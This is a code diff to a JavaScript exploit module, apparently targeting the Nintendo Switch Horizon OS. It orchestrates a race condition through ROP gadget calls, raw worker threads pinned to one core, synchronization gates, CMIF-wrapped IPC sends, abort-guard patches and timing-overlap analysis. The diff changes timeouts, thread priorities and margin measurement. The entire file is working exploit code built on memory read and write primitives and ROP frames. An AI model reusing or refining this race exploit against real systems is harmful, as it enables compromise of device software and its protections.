@@ -1,13 +1,19 @@
-// Wave orchestration helpers for the reserved-gap race.
-// Provides: CMIF context wrapping, synchronization gate layout,
-//   worker step helpers, frame argument addressing, frame backup/restore,
-//   wave execution, and timing/overlap analysis.
-// Depends on: constants.js, memory.js, transport.js, decode.js,
-//   rop.js, raw-threads.js, format.js
+/*
+ * Wave orchestration for the reserved-gap race.
+ *
+ * Covers CMIF context wrapping, the synchronization gate layout, the worker step
+ * helpers, frame argument addressing, frame backup and restore, wave execution,
+ * and the timing and overlap analysis.
+ *
+ * Reads globals from config.mjs, memory.js, transport.js, decode.js, rop.js,
+ * threads.js and format.js.
+ */
 
-// ── CMIF context wrapping ────────────────────────────────────────
-// Apply a CMIF context token to a prepared IPC packet.
-// Converts HIPC type 4 (Request) to type 6 (RequestWithContext).
+/*
+ * ----- CMIF context wrapping -----
+ * Stamp a prepared IPC packet with a CMIF context token, which turns HIPC type 4
+ * (Request) into type 6 (RequestWithContext).
+ */
 function applyCmifContext(pkt, ctx) {
     var first = Number(read32(pkt)) >>> 0;
     var second = Number(read32(pkt + 4n)) >>> 0;
@@ -28,9 +34,13 @@ function applyCmifContext(pkt, ctx) {
     write32(pkt + BigInt(at + 12), BigInt(ctx));
 }
 
-// ── Synchronization gate block ───────────────────────────────────
-// Allocate and name the gate block used by all wave workers.
-// Returns an object with named addresses for every gate and flag.
+/*
+ * ----- Synchronization gate block -----
+ * Allocate the gate block every wave worker waits on, and name each gate and flag
+ * inside it.
+ *
+ * Returns an object holding the address of each one.
+ */
 function createGateBlock() {
     var block = allocPage(0x10000);
     call_rop(GADGET_MEMSET, block, 0n, BigInt(0x10000));
@@ -47,14 +57,60 @@ function createGateBlock() {
         sampledEarlyHole:   block + 0x800n,
         zeroByte:              block + 0x900n,
         spacingDecision:       block + 0xA00n,
-        roleDoneFlags:         block + 0xB00n
+        roleDoneFlags:         block + 0xB00n,
+        /*
+         * One word per held role (canary plus the dose slots), at `heldReadyGate + 4 * i`.
+         * A held role raises its word immediately before its send; the trigger waits for all
+         * of them and then sleeps 100 us, so every held span starts before the first copy and
+         * is still in flight when it leaves. The block is memset by the wave reset.
+         */
+        heldReadyGate:         block + 0xE00n,
+        /*
+         * Persistent field-copy pool: two alternating start gates so a stale
+         * completion cannot release the next wave, one completion word per worker
+         * role, the stop flag the worker checks after every wake, and the flag
+         * that turns the trigger's compound extra sends on.
+         */
+        alternateMasterGate:       block + 0x1500n,
+        poolCompletionGates: [block + 0x1600n, block + 0x1700n, block + 0x1800n,
+            block + 0x1900n, block + 0x1A00n],
+        poolStopFlag:              block + 0x1B00n,
+        compoundRunFlag:           block + 0x1C00n,
+        /*
+         * The main copy wave runs the active roles on the VM pool, so it needs one
+         * completion gate per worker. These live above the pool slots and are cleared
+         * by the same gate-block memset as every other wave gate.
+         */
+        vmPoolCompletionGates: [block + 0x3000n, block + 0x3100n, block + 0x3200n,
+            block + 0x3300n, block + 0x3400n, block + 0x3500n, block + 0x3600n,
+            block + 0x3700n, block + 0x3800n, block + 0x3900n, block + 0x3A00n,
+            block + 0x3B00n, block + 0x3C00n],
+        vmPoolStopFlag:            block + 0x3D00n,
+        compoundFlag:              block + 0x2080n
     };
 }
 
-// ── Worker step helpers ──────────────────────────────────────────
-// Each returns a call descriptor for buildRawFrame.
-function WAIT(addr)       {
-    return { fn: F_WaitForAddress,  args: [addr, 0n, 1n, 5000000000n] };
+/*
+ * ----- Worker step helpers -----
+ * Each helper returns a call descriptor for buildRawFrame.
+ */
+
+/*
+ * Worker deadlines, shared by both executors.
+ *
+ * Healthy waves finish in tens of milliseconds, and the W9 probes measured up to ~18 ms on
+ * the loaded heap, so the release and bottleneck gates keep a 100 ms budget. Guard readiness
+ * gates come after that release: a guard only sleeps <=250 us before its tick and ready word,
+ * so 20 ms bounds a missing guard without slowing the wave. The gate wait stays shorter than
+ * the host deadline so a VM worker can take its timeout branch before the host gives up.
+ */
+var WORKER_WAIT_TIMEOUT_NS = 100000000n;   // 100 ms default gate wait
+var WAVE_POLL_TIMEOUT_US = 1200000;        // 1.2 s host poll for all worker sends
+var WAVE_JOIN_TIMEOUT_MS = 400;            // 400 ms shared by every worker join
+
+function WAIT(addr, timeoutNs) {
+    var timeout = timeoutNs === undefined ? WORKER_WAIT_TIMEOUT_NS : timeoutNs;
+    return { fn: F_WaitForAddress,  args: [addr, 0n, 1n, timeout] };
 }
 function SIGNAL(addr)     {
     return { fn: F_SignalToAddress,  args: [addr, 1n, 0n, 0x7FFFFFFFn] };
@@ -75,9 +131,11 @@ function MCPY(dst, src, len){
     return { fn: GADGET_MEMCPY,    args: [dst, src, BigInt(len), 0n] };
 }
 
-// ── Frame argument slot ──────────────────────────────────────────
-// Compute the address of a specific argument within a ROP frame.
-// Used to patch frame contents between waves (e.g. swapping handles).
+/*
+ * ----- Frame argument slot -----
+ * Compute where one argument of one step sits inside a ROP frame. Patching a frame
+ * between waves goes through here, for instance to swap a handle.
+ */
 function frameArgSlot(frameAddr, count, stepIndex, argIndex) {
     var tables = 0x1000;
     var s = (Math.ceil((tables + count * 0x100) / 0x1000) * 0x1000) + 0x10000;
@@ -104,26 +162,35 @@ function frameArgSlot(frameAddr, count, stepIndex, argIndex) {
     return frameAddr + BigInt(sp + 0x28);
 }
 
-// ── Frame backup and restore ─────────────────────────────────────
+// ----- Frame backup and restore -----
 
-// Build frames from plans, apply trigger abort-guard patches,
-// and save backups. Returns { frames, backups, pktBackups }.
-//
-// plans:    array of step arrays (from buildPlans)
-// packets:  array of REQ packet addresses
-// triggerBuf: address of the trigger's first slot buffer
-// sendIndices: array of 13 last-SEND step indices
-function buildWaveFrames(plans, packets, triggerBuf, sendIndices) {
-    var frames = plans.map(function(p) {
-        return buildRawFrame(p);
-    });
+/**
+ * Build the worker frames, patch the trigger abort guards, and keep a pristine copy
+ * of every frame and packet.
+ *
+ * `sendIndices` holds the last SEND step of each of the 13 worker roles.
+ *
+ * `sharedPktBackups` reuses the packet backups of another frame set. A second plan
+ * that only changes one role's steps sends the same packets, so rebuilding their
+ * backups would allocate thirteen pages to hold the same bytes twice.
+ *
+ * @returns {{frames: object[], backups: bigint[], pktBackups: bigint[]}}
+ */
+function buildWaveFrames(plans, packets, triggerBuf, sendIndices, sharedPktBackups) {
+    var frames = new Array(13);
+
+    for (var role = 0; role < 13; role++) {
+        if (plans[role]) {
+            frames[role] = buildRawFrame(plans[role]);
+        }
+    }
 
     // Trigger frame (role 12): wire abort-guard copy-to-length patches.
-    // Each abort-guard pair is MCPY(0n, flag, 4) followed by
-    // MCPY(triggerBuf, zeroByte, 0). The first MCPY's dst (0n) is
-    // patched to point at the second MCPY's length slot, so the
-    // sampled flag value becomes the copy length at runtime.
-    // Find them dynamically: any MCPY with dst === 0n is an abort-guard.
+    /* Every abort guard is a pair: MCPY(0n, flag, 4) then
+     * MCPY(triggerBuf, zeroByte, 0). The first MCPY's destination (0n) gets patched
+     * to point at the second MCPY's length slot, so the sampled flag value becomes
+     * the copy length at runtime. A MCPY with dst === 0n marks one of these guards.
+     */
     var tf = frames[12].frame;
     var tc = frames[12].count;
     var triggerPlan = plans[12];
@@ -137,40 +204,61 @@ function buildWaveFrames(plans, packets, triggerBuf, sendIndices) {
 
     var frameBackups = [];
     for (var i = 0; i < 13; i++) {
+        if (!frames[i]) {
+            continue;
+        }
+
         var bk = allocPage(frames[i].size);
         call_rop(GADGET_MEMCPY, bk, frames[i].frame, BigInt(frames[i].size));
-        frameBackups.push(bk);
+        frameBackups[i] = bk;
     }
 
-    var pktBackups = [];
-    for (var i = 0; i < 13; i++) {
-        var bk = allocPage(0x2000);
-        call_rop(GADGET_MEMCPY, bk, packets[i], 0x1000n);
-        pktBackups.push(bk);
+    var pktBackups = sharedPktBackups || [];
+
+    if (!sharedPktBackups) {
+        for (var i = 0; i < 13; i++) {
+            if (!packets[i]) {
+                continue;
+            }
+
+            pktBackups[i] = allocPage(0x2000);
+            call_rop(GADGET_MEMCPY, pktBackups[i], packets[i], 0x1000n);
+        }
     }
 
     return { frames: frames, backups: frameBackups, pktBackups: pktBackups };
 }
 
-// Allocate reusable per-worker buffers (stack, handleBuf, waitBuf).
-function allocWorkerResources(count) {
+// Allocate the per-worker buffers that get reused: stack, handleBuf, waitBuf.
+function allocWorkerResources(roles) {
     var resources = [];
-    for (var i = 0; i < (count || 13); i++) {
-        resources.push({
+
+    for (var index = 0; index < roles.length; index++) {
+        var role = roles[index];
+        resources[role] = {
             stack: allocPage(RAW_THREAD_STACK_SIZE),
             handleBuf: allocPage(0x10),
             waitBuf: allocPage(0x20)
-        });
+        };
     }
+
     return resources;
 }
 
-// Reset all wave state: gates, packets, frames, trigger buffer.
-// extraBackups: { packets: [{pkt, backup}], triggerBuf, triggerFirstByte }
+/*
+ * Put the wave state back where the last wave found it: gates, packets, frames and
+ * the trigger buffer.
+ *
+ * extraBackups is { packets: [{pkt, backup}], triggerBuf, triggerFirstByte }.
+ */
 function resetWaveState(frames, backups, packets, pktBackups, gates, extra) {
     call_rop(GADGET_MEMSET, gates.block, 0n, BigInt(0x10000));
 
-    for (var k = 0; k < 13; k++) {
+    for (var k = 0; k < frames.length; k++) {
+        if (!frames[k]) {
+            continue;
+        }
+
         call_rop(GADGET_MEMCPY, packets[k], pktBackups[k], 0x1000n);
     }
 
@@ -184,18 +272,26 @@ function resetWaveState(frames, backups, packets, pktBackups, gates, extra) {
         write8(extra.triggerBuf, BigInt(extra.triggerFirstByte || 0x2F));
     }
 
-    for (var k = 0; k < 13; k++) {
+    for (var k = 0; k < frames.length; k++) {
+        if (!frames[k]) {
+            continue;
+        }
+
         call_rop(GADGET_MEMCPY, frames[k].frame, backups[k], BigInt(frames[k].size));
     }
 }
 
-// ── Wave execution ───────────────────────────────────────────────
+// ----- Wave execution -----
 
-// Run one wave: create, start, signal, poll, join all workers.
-// workerRoles lists the active slot indices (e.g. [0,1,2,3,4,5,6,9,10,11,12]).
-// Priorities are assigned contiguously in workerRoles order so the
-// kernel scheduler fires them deterministically on a single core.
-// Returns { created, pinned, started, done, joined, workerStateSafe, workers }
+/*
+ * Run one wave: create every worker, start them, signal the gate, poll, then join.
+ *
+ * workerRoles lists the active slot indices, for example
+ * [0,1,2,3,4,5,6,9,10,11,12]. Priorities are assigned contiguously in that order;
+ * Horizon runs the highest-priority runnable worker first on the pinned core.
+ *
+ * Returns { created, pinned, started, done, joined, workerStateSafe, workers }.
+ */
 function executeWave(frames, scheduling, resources, gates, sendIndices,
                      workerRoles) {
 
@@ -206,18 +302,8 @@ function executeWave(frames, scheduling, resources, gates, sendIndices,
     var createFailed = false;
     for (var wi = 0; wi < workerCount; wi++) {
         var role = workerRoles[wi];
-        // One priority for every worker, as the pre-merge engine had.
-        //
-        // Upstream staggers them (base + index) so the single pinned core runs
-        // them in role order. On this console the trigger -- role 12, the
-        // lowest priority of the set -- is then only scheduled when every other
-        // worker blocks, and a wave was observed where it never signalled its
-        // gates at all: the guards waited, `svcWaitSynchronization` timed out
-        // after five seconds, and the run ended "worker state unsafe" with no
-        // cleanup, i.e. a hard reboot. Equal priorities round-robin, so no role
-        // can be starved by the others.
         workers[role] = createRawWorker(frames[role].frame,
-                                        { priority: scheduling.priority, core: pinCore },
+                                        { priority: scheduling.priority + wi, core: pinCore },
                                         resources[role]);
 
         if (workers[role].rc !== 0) {
@@ -251,7 +337,8 @@ function executeWave(frames, scheduling, resources, gates, sendIndices,
     // Set a single-core affinity mask before any worker can run.
     var pinned = 0;
     for (var wi = 0; wi < workerCount; wi++) {
-        var pinRc = pinWorkerToCore(workers[workerRoles[wi]].handle, pinCore);
+        var roleForPin = workerRoles[wi];
+        var pinRc = pinWorkerToCore(workers[roleForPin].handle, pinCore);
 
         if (pinRc === 0) {
             pinned++;
@@ -281,6 +368,7 @@ function executeWave(frames, scheduling, resources, gates, sendIndices,
         write8(gates.block, 0n);
         call_rop(F_SignalToAddress, gates.masterGate, 1n, 0n, 0x7FFFFFFFn);
         var safe = true;
+        var startJoinDeadline = Date.now() + WAVE_JOIN_TIMEOUT_MS;
         for (var wi = 0; wi < workerCount; wi++) {
             var role = workerRoles[wi];
 
@@ -293,7 +381,15 @@ function executeWave(frames, scheduling, resources, gates, sendIndices,
                 continue;
             }
 
-            var rc = waitRawThread(workers[role].handle, 5000000000n,
+            var remainingMs = startJoinDeadline - Date.now();
+
+            if (remainingMs <= 0) {
+                safe = false;
+                continue;
+            }
+
+            var rc = waitRawThread(workers[role].handle,
+                                   BigInt(Math.ceil(remainingMs)) * 1000000n,
                                    resources[role].waitBuf);
 
             if (rc === 0) {
@@ -308,14 +404,22 @@ function executeWave(frames, scheduling, resources, gates, sendIndices,
             workerStateSafe: safe, workers: workers };
     }
 
-    // Let workers settle at their gates. Single core, priority-ordered:
-    // workers reach WAIT(masterGate) within microseconds. 2ms is plenty.
+    /*
+     * Give the workers time to settle on their gates. On a single core with
+     * priority order they reach WAIT(masterGate) within microseconds, so 2ms is
+     * plenty.
+     */
     call_rop(F_Sleep, 2000000n);
+
     var signalResult = call_rop(F_SignalToAddress,
                                 gates.masterGate, 1n, 0n, 0x7FFFFFFFn);
     var waveT0 = call_rop(F_Tick);
 
-    // Poll for all active workers to finish their last SEND.
+    /*
+     * Poll until every active worker has finished its last SEND, giving up after the shared
+     * 1.2 s budget. The bound is expressed in microseconds, not in raw ticks, so a different
+     * counter rate cannot stretch it.
+     */
     var done = 0;
     for (var iter = 0; iter < 30000; iter++) {
         done = 0;
@@ -333,19 +437,27 @@ function executeWave(frames, scheduling, resources, gates, sendIndices,
             break;
         }
 
-        if (call_rop(F_Tick) - waveT0 > 480000000n) {
+        if (ticksToUs(call_rop(F_Tick) - waveT0) > WAVE_POLL_TIMEOUT_US) {
             break;
         }
 
         call_rop(F_Sleep, 200000n);
     }
 
-    // Join all active threads.
     var joined = 0;
     var safe = true;
+    var joinDeadline = Date.now() + WAVE_JOIN_TIMEOUT_MS;
     for (var wi = 0; wi < workerCount; wi++) {
         var role = workerRoles[wi];
-        var rc = waitRawThread(workers[role].handle, 5000000000n,
+        var remainingMs = joinDeadline - Date.now();
+
+        if (remainingMs <= 0) {
+            safe = false;
+            continue;
+        }
+
+        var rc = waitRawThread(workers[role].handle,
+                               BigInt(Math.ceil(remainingMs)) * 1000000n,
                                resources[role].waitBuf);
 
         if (rc === 0) {
@@ -364,18 +476,28 @@ function executeWave(frames, scheduling, resources, gates, sendIndices,
     };
 }
 
-// ── Timing and overlap analysis ──────────────────────────────────
+// ----- Timing and overlap analysis -----
 
-// Collect send-interval spans from frame results.
-// Returns array of { name, start, end } for each role whose SEND completed.
-function collectSpans(frames, sendIndices, roleLabels) {
+/*
+ * Collect the send-interval spans from the frame results: one { name, start, end }
+ * per role whose SEND completed.
+ */
+function collectSpans(frames, sendIndices, roleLabels, firstSendIndices) {
     var spans = [];
     for (var i = 0; i < sendIndices.length; i++) {
-        if (sendIndices[i] < 0) {
+        /* An empty role slot carries no send index: reject -1 and the undefined hole a
+         * sparse index list can leave. */
+        if (!(sendIndices[i] >= 0)) {
             continue;
         }
 
-        var pre = readFrameResult(frames[i].frame, sendIndices[i] - 1);
+        /*
+         * A role with several sends spans from the tick before its first send to the tick after
+         * its last one; reading both ends off the last send covered only the final copy.
+         */
+        var startIndex = Array.isArray(firstSendIndices) && firstSendIndices[i] >= 0
+            ? firstSendIndices[i] : sendIndices[i];
+        var pre = readFrameResult(frames[i].frame, startIndex - 1);
         var post = readFrameResult(frames[i].frame, sendIndices[i] + 1);
 
         if (pre === FRAME_SENTINEL || post === FRAME_SENTINEL) {
@@ -387,7 +509,6 @@ function collectSpans(frames, sendIndices, roleLabels) {
     return spans;
 }
 
-// Find a named span.
 function getSpan(spans, name) {
     for (var i = 0; i < spans.length; i++) {
         if (spans[i].name === name) {
@@ -397,16 +518,19 @@ function getSpan(spans, name) {
     return null;
 }
 
-// Qualify the overlap window: check which overlapRoles have the right
-// timing relationship with the trigger span.
-// throughRoles: must start before trigger.start AND end after trigger.end
-// heldRoles: must start before trigger.start AND end after trigger.start
-//
-// Returns { shapeCount, shapeMissing[], pendingDuring[], receiveMarginUs }
+/*
+ * Qualify the overlap window: check which overlapRoles sit where they should
+ * relative to the trigger span.
+ *
+ * throughRoles must start before trigger.start and end after trigger.end.
+ * heldRoles must start before trigger.start and end after trigger.start.
+ *
+ * Returns { shapeCount, shapeMissing[], pendingDuring[], receiveMarginUs }.
+ */
 function qualifyOverlap(spans, trigSpan, overlapRoles, throughRoles, heldRoles) {
     if (!trigSpan) {
-        return { shapeCount: 0, shapeMissing: [], pendingDuring: [],
-            receiveMarginUs: null };
+        return {shapeCount: 0, shapeMissing: [], pendingDuring: [],
+            receiveMarginUs: null};
     }
 
     var pendingDuring = [];
@@ -431,19 +555,48 @@ function qualifyOverlap(spans, trigSpan, overlapRoles, throughRoles, heldRoles) 
     });
 
     var holeSpan = getSpan(spans, "bottleneck");
-    var guard1Span = getSpan(spans, "guard1");
-    var receiveMarginUs = (holeSpan && guard1Span)
-        ? ticksToUs(holeSpan.end - guard1Span.start) : null;
+    /*
+     * The tightest dose slot, not a hardcoded label: the margin must pass at the weakest link,
+     * and which slot starts last follows the guard delays, not the role naming.
+     */
+    var tightestGuard = null;
+
+    for (var gi = 0; gi < spans.length; gi++) {
+        var candidate = spans[gi];
+
+        if (candidate.name.indexOf("guard") !== 0 && candidate.name.indexOf("filler") !== 0) {
+            continue;
+        }
+
+        if (!tightestGuard || candidate.start > tightestGuard.start) {
+            tightestGuard = candidate;
+        }
+    }
+
+    var marginUsRaw = (holeSpan && tightestGuard)
+        ? ticksToUs(holeSpan.end - tightestGuard.start) : null;
+    var receiveMarginUs = marginUsRaw;
+
+    /*
+     * A margin of minutes is not a margin: it means one of the two ends came from a slot the
+     * frame no longer stamps, so the subtraction is meaningless. Report it unmeasured instead of
+     * letting a fake number decide a gate.
+     */
+    if (receiveMarginUs !== null && Math.abs(receiveMarginUs) > 1000000) {
+        receiveMarginUs = null;
+    }
 
     return {
         shapeCount: overlapRoles.length - shapeMissing.length,
         shapeMissing: shapeMissing,
         pendingDuring: pendingDuring,
-        receiveMarginUs: receiveMarginUs
+        receiveMarginUs: receiveMarginUs,
+        marginUsRaw: marginUsRaw,
+        marginSpan: tightestGuard ? tightestGuard.name : null
     };
 }
 
-// Find the index of the last SEND step in a plan.
+// Index of the last SEND step in a plan.
 function findLastSendIndex(plan) {
     var last = -1;
     for (var k = 0; k < plan.length; k++) {
@@ -454,7 +607,7 @@ function findLastSendIndex(plan) {
     return last;
 }
 
-// Find the index of the SEND step for a specific packet.
+// Index of the SEND step that carries a given packet.
 function findSendForPacket(plan, packet) {
     for (var k = 0; k < plan.length; k++) {
         if (plan[k].fn === IPC_SEND_DISPATCHER && plan[k].args[1] === packet) {
@@ -464,9 +617,9 @@ function findSendForPacket(plan, packet) {
     return -1;
 }
 
-// Read a role's send transport code (0 = success, or error).
+// Read a role's send transport code: 0 means success, anything else is the error.
 function roleSendCode(frames, role, sendIndex) {
-    if (sendIndex < 0) {
+    if (!(sendIndex >= 0)) {
         return null;
     }
 
